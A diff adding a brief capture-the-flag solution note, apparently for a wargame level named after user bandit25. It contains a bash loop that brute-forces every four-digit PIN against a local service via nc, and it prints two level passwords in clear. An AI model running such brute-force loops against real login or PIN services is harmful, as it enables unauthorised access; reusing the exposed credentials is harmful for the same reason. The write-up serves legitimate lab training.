@@ -1,0 +1,15 @@
+wrong! Please enter the correct current password and pincode. Try again.
+Correct!
+The password of user bandit25 is iCi86ttT4KSNe1armKiwbQNmB3YJP3q4
+
+SCRIPT USED================================================
+
+# This sends all 10,000 lines into ONE connection
+
+for pin in {0000..9999}; do
+
+    echo "gb8KRRCsshuZXI0tUuR6ypOFjiZbf3G8 $pin"
+
+done | nc localhost 30002 > /tmp/results.txt
+
+
